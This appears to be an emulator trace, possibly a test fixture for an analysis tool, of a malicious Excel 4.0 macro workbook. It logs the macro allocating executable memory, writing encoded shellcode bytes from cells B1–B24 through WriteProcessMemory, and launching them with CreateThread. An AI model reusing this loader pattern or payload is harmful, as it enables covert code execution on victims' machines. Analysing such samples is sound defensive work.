@@ -1,0 +1,187 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Macro1!A1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Macro1!A1
+XLM:A1                                           , FullEvaluation    , B1()
+XLM:B1                                           , FullEvaluation    , BYTES[20](DA D0 BB 1F 79 1C 83 D9 74 24 F4 5F 33 C9 B1 70 83 C7 04 31)
+XLM:B2                                           , FullEvaluation    , BYTES[20](5F 14 03 5F 0B 9B E9 7F DB D2 12 80 1B 85 9B 65 2A 97 F8 EE)
+XLM:B3                                           , FullEvaluation    , BYTES[20](1E 27 8A A3 92 CC DE 57 21 A0 F6 58 82 0F 21 56 13 BE ED 34)
+XLM:B4                                           , FullEvaluation    , BYTES[20](D7 A0 91 46 0B 03 AB 88 5E 42 EC F5 90 16 A5 72 02 87 C2 C7)
+XLM:B5                                           , FullEvaluation    , BYTES[20](9E A6 04 4C 9E D0 21 93 6A 6B 2B C4 C2 E0 63 FC 69 AE 53 FD)
+XLM:B6                                           , FullEvaluation    , BYTES[20](BE AC A8 B4 CB 07 5A 47 1D 56 A3 79 61 35 9A B5 6C 47 DA 72)
+XLM:B7                                           , FullEvaluation    , BYTES[20](8E 32 10 81 33 45 E3 FB EF C0 F6 5C 64 72 D3 5D A9 E5 90 52)
+XLM:B8                                           , FullEvaluation    , BYTES[20](06 61 FE 76 99 A6 74 82 12 49 5B 02 60 6E 7F 4E 33 0F 26 2A)
+XLM:B9                                           , FullEvaluation    , BYTES[20](92 30 38 92 4B 95 32 31 98 AF 18 5E 30 D5 D6 9E A4 62 7E F1)
+XLM:B10                                          , FullEvaluation    , BYTES[20](5D 04 66 59 F5 5A 10 44 02 9C 0B B9 F3 35 E3 ED 5C EC 63 28)
+XLM:B11                                          , FullEvaluation    , BYTES[20](34 69 D3 B3 6D 62 7B 17 BC BC 2D F6 D4 3D 9F A9 42 12 4C 1A)
+XLM:B12                                          , FullEvaluation    , BYTES[20](FA C5 FB 05 3C 16 2E D2 8F B0 E0 F7 5D 2B 03 CA 01 2F 51 78)
+XLM:B13                                          , FullEvaluation    , BYTES[20](93 7E 04 2C 7B 6A FD E2 40 93 2B 73 70 01 C4 DF 14 56 D7 DF)
+XLM:B14                                          , FullEvaluation    , BYTES[20](E4 DF F8 8A E0 8F 92 55 BE 47 16 2C A0 1E 27 65 ED E1 8F D1)
+XLM:B15                                          , FullEvaluation    , BYTES[20](5A 49 66 B6 49 73 9E 3D 6E AE 1B 01 E5 72 6F 8D 81 F5 6F 91)
+XLM:B16                                          , FullEvaluation    , BYTES[20](89 1E BE 78 1B E0 41 7B F3 4D BE 84 FC A1 25 09 6D CE D5 88)
+XLM:B17                                          , FullEvaluation    , BYTES[20](03 71 75 20 CD E8 01 A3 11 18 9A 1A D1 81 0D 37 D3 57 AC 97)
+XLM:B18                                          , FullEvaluation    , BYTES[20](B9 A5 DA 15 6A C2 C0 EC 4E 5D 0A C5 FD 53 34 80 B9 90 B7 64)
+XLM:B19                                          , FullEvaluation    , BYTES[20](7D CC 3A 3A 59 E5 75 03 15 F6 25 D2 03 91 D7 42 22 83 27 BF)
+XLM:B20                                          , FullEvaluation    , BYTES[20](B1 84 AC 6D E1 81 8D 1A 07 E0 0D B7 77 79 49 13 7B D1 01 33)
+XLM:B21                                          , FullEvaluation    , BYTES[20](AE 86 0B 98 4F FD D7 F3 AB 15 19 58 DB 2F 30 D8 49 4F E8 8D)
+XLM:B22                                          , FullEvaluation    , BYTES[20](6D F8 7B 63 E6 69 FB 7C 2D 1F 03 EB 3D 55 A1 BD 42 43 4E D1)
+XLM:B23                                          , FullEvaluation    , BYTES[20](43 93 70 A0 CE 02 EB 74 01 F5 96 0E 04 09 B1 EB 39 F6 BE C7)
+XLM:B24                                          , FullEvaluation    , BYTES[12](EB 38 73 1A DD 08 46 6E 0F 5E 9D 8E)
+XLM:B25                                          , FullEvaluation    , RETURN()
+XLM:A2                                           , HostAction        , CALL("Kernel32","VirtualAlloc","JJJJJ",0,1000000,4096,64)
+WINRT                                            , CallDLL           , kernel32.VirtualAlloc(lpAddress=0x0,dwSize=1000000,flAllocationType=0x1000,flProtect=0x40) -> 0x1000 [FullEvaluation]
+XLM:A3                                           , FullEvaluation    , SELECT(B1:A1000:IV1000:B1:B65536,B1)
+XLM:A4                                           , FullEvaluation    , SET.VALUE(C1,0)
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4096,BYTES[20](DA D0 BB 1F 79 1C 83 D9 74 24 F4 5F 33 C9 B1 70 83 C7 04 31),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x1000,lpBuffer=BYTES[20](DA D0 BB 1F 79 1C 83 D9 74 24 F4 5F 33 C9 B1 70 83 C7 04 31),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,1)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4116,BYTES[20](5F 14 03 5F 0B 9B E9 7F DB D2 12 80 1B 85 9B 65 2A 97 F8 EE),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x1014,lpBuffer=BYTES[20](5F 14 03 5F 0B 9B E9 7F DB D2 12 80 1B 85 9B 65 2A 97 F8 EE),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,2)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4136,BYTES[20](1E 27 8A A3 92 CC DE 57 21 A0 F6 58 82 0F 21 56 13 BE ED 34),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x1028,lpBuffer=BYTES[20](1E 27 8A A3 92 CC DE 57 21 A0 F6 58 82 0F 21 56 13 BE ED 34),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,3)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4156,BYTES[20](D7 A0 91 46 0B 03 AB 88 5E 42 EC F5 90 16 A5 72 02 87 C2 C7),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x103c,lpBuffer=BYTES[20](D7 A0 91 46 0B 03 AB 88 5E 42 EC F5 90 16 A5 72 02 87 C2 C7),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,4)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4176,BYTES[20](9E A6 04 4C 9E D0 21 93 6A 6B 2B C4 C2 E0 63 FC 69 AE 53 FD),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x1050,lpBuffer=BYTES[20](9E A6 04 4C 9E D0 21 93 6A 6B 2B C4 C2 E0 63 FC 69 AE 53 FD),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,5)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4196,BYTES[20](BE AC A8 B4 CB 07 5A 47 1D 56 A3 79 61 35 9A B5 6C 47 DA 72),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x1064,lpBuffer=BYTES[20](BE AC A8 B4 CB 07 5A 47 1D 56 A3 79 61 35 9A B5 6C 47 DA 72),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,6)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4216,BYTES[20](8E 32 10 81 33 45 E3 FB EF C0 F6 5C 64 72 D3 5D A9 E5 90 52),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x1078,lpBuffer=BYTES[20](8E 32 10 81 33 45 E3 FB EF C0 F6 5C 64 72 D3 5D A9 E5 90 52),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,7)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4236,BYTES[20](06 61 FE 76 99 A6 74 82 12 49 5B 02 60 6E 7F 4E 33 0F 26 2A),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x108c,lpBuffer=BYTES[20](06 61 FE 76 99 A6 74 82 12 49 5B 02 60 6E 7F 4E 33 0F 26 2A),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,8)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4256,BYTES[20](92 30 38 92 4B 95 32 31 98 AF 18 5E 30 D5 D6 9E A4 62 7E F1),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x10a0,lpBuffer=BYTES[20](92 30 38 92 4B 95 32 31 98 AF 18 5E 30 D5 D6 9E A4 62 7E F1),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,9)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4276,BYTES[20](5D 04 66 59 F5 5A 10 44 02 9C 0B B9 F3 35 E3 ED 5C EC 63 28),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x10b4,lpBuffer=BYTES[20](5D 04 66 59 F5 5A 10 44 02 9C 0B B9 F3 35 E3 ED 5C EC 63 28),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,10)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4296,BYTES[20](34 69 D3 B3 6D 62 7B 17 BC BC 2D F6 D4 3D 9F A9 42 12 4C 1A),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x10c8,lpBuffer=BYTES[20](34 69 D3 B3 6D 62 7B 17 BC BC 2D F6 D4 3D 9F A9 42 12 4C 1A),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,11)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4316,BYTES[20](FA C5 FB 05 3C 16 2E D2 8F B0 E0 F7 5D 2B 03 CA 01 2F 51 78),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x10dc,lpBuffer=BYTES[20](FA C5 FB 05 3C 16 2E D2 8F B0 E0 F7 5D 2B 03 CA 01 2F 51 78),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,12)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4336,BYTES[20](93 7E 04 2C 7B 6A FD E2 40 93 2B 73 70 01 C4 DF 14 56 D7 DF),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x10f0,lpBuffer=BYTES[20](93 7E 04 2C 7B 6A FD E2 40 93 2B 73 70 01 C4 DF 14 56 D7 DF),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,13)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4356,BYTES[20](E4 DF F8 8A E0 8F 92 55 BE 47 16 2C A0 1E 27 65 ED E1 8F D1),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x1104,lpBuffer=BYTES[20](E4 DF F8 8A E0 8F 92 55 BE 47 16 2C A0 1E 27 65 ED E1 8F D1),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,14)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4376,BYTES[20](5A 49 66 B6 49 73 9E 3D 6E AE 1B 01 E5 72 6F 8D 81 F5 6F 91),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x1118,lpBuffer=BYTES[20](5A 49 66 B6 49 73 9E 3D 6E AE 1B 01 E5 72 6F 8D 81 F5 6F 91),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,15)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4396,BYTES[20](89 1E BE 78 1B E0 41 7B F3 4D BE 84 FC A1 25 09 6D CE D5 88),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x112c,lpBuffer=BYTES[20](89 1E BE 78 1B E0 41 7B F3 4D BE 84 FC A1 25 09 6D CE D5 88),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,16)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4416,BYTES[20](03 71 75 20 CD E8 01 A3 11 18 9A 1A D1 81 0D 37 D3 57 AC 97),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x1140,lpBuffer=BYTES[20](03 71 75 20 CD E8 01 A3 11 18 9A 1A D1 81 0D 37 D3 57 AC 97),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,17)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4436,BYTES[20](B9 A5 DA 15 6A C2 C0 EC 4E 5D 0A C5 FD 53 34 80 B9 90 B7 64),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x1154,lpBuffer=BYTES[20](B9 A5 DA 15 6A C2 C0 EC 4E 5D 0A C5 FD 53 34 80 B9 90 B7 64),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,18)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4456,BYTES[20](7D CC 3A 3A 59 E5 75 03 15 F6 25 D2 03 91 D7 42 22 83 27 BF),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x1168,lpBuffer=BYTES[20](7D CC 3A 3A 59 E5 75 03 15 F6 25 D2 03 91 D7 42 22 83 27 BF),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,19)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4476,BYTES[20](B1 84 AC 6D E1 81 8D 1A 07 E0 0D B7 77 79 49 13 7B D1 01 33),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x117c,lpBuffer=BYTES[20](B1 84 AC 6D E1 81 8D 1A 07 E0 0D B7 77 79 49 13 7B D1 01 33),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,20)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4496,BYTES[20](AE 86 0B 98 4F FD D7 F3 AB 15 19 58 DB 2F 30 D8 49 4F E8 8D),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x1190,lpBuffer=BYTES[20](AE 86 0B 98 4F FD D7 F3 AB 15 19 58 DB 2F 30 D8 49 4F E8 8D),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,21)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4516,BYTES[20](6D F8 7B 63 E6 69 FB 7C 2D 1F 03 EB 3D 55 A1 BD 42 43 4E D1),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x11a4,lpBuffer=BYTES[20](6D F8 7B 63 E6 69 FB 7C 2D 1F 03 EB 3D 55 A1 BD 42 43 4E D1),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,22)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4536,BYTES[20](43 93 70 A0 CE 02 EB 74 01 F5 96 0E 04 09 B1 EB 39 F6 BE C7),20,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x11b8,lpBuffer=BYTES[20](43 93 70 A0 CE 02 EB 74 01 F5 96 0E 04 09 B1 EB 39 F6 BE C7),nSize=20,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,23)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4556,BYTES[12](EB 38 73 1A DD 08 46 6E 0F 5E 9D 8E),12,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x11cc,lpBuffer=BYTES[12](EB 38 73 1A DD 08 46 6E 0F 5E 9D 8E),nSize=12,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,24)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:A6                                           , HostAction        , 	CALL("Kernel32","WriteProcessMemory","JJJCJJ",-1,4576,BYTES[12](27 4D 61 63 72 6F 31 27 21 42 32 35),1,0)
+WINRT                                            , CallDLL           , kernel32.WriteProcessMemory(hProcess=-1,lpBaseAddress=0x11e0,lpBuffer=BYTES[12](27 4D 61 63 72 6F 31 27 21 42 32 35),nSize=1,lpNumberOfBytesWritten=0x0) -> TRUE [FullEvaluation]
+XLM:A7                                           , FullEvaluation    , 	SET.VALUE(C1,25)
+XLM:A8                                           , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:A9                                           , FullEvaluation    , NEXT
+XLM:A5                                           , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [false]
+XLM:A10                                          , HostAction        , CALL("Kernel32","CreateThread","JJJJJJJ",0,0,4096,0,0,0)
+WINRT                                            , CallDLL           , kernel32.CreateThread(lpThreadAttributes=0x0,dwStackSize=0,lpStartAddress=0x1000,lpParameter=0x0,dwCreationFlags=0x0,lpThreadId=0x0) -> 0x1 [FullEvaluation]
+XLM:A11                                          , End               , HALT()
